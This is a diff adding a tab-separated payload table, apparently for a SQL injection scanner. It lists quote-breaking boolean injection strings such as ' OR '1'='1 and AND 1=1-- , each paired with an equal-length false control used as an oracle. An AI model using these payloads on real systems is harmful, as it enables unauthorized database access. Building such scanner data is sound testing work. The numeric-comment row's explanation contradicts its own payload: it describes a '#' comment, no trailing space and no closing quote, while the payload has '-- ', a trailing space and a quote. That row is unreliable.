@@ -1,0 +1,4 @@
+id	applies	depth	risk	payload	oracle	oracle_arg	why
+single-quote-or	SqlOrLookup	standard	critical	{sample}' OR '1'='1	bool_diff_false	{sample}' OR '1'='2	true and false predicates of *identical length*: a length difference is a confound no judge can separate from a real boolean effect, so this pair is built to have none
+double-quote-or	SqlOrLookup	deep	critical	{sample}" OR "1"="1	bool_diff_false	{sample}" OR "1"="2	same equal-length pair for a value the target interpolates inside double quotes
+numeric-comment	SqlOrLookup	deep	critical	{sample}' AND 1=1-- 	bool_diff_false	{sample}' AND 1=2-- 	MySQL line comment (`#`, no trailing space to be stripped by an editor): for a query that needs no closing quote; both halves carry the same comment so only the truth value differs
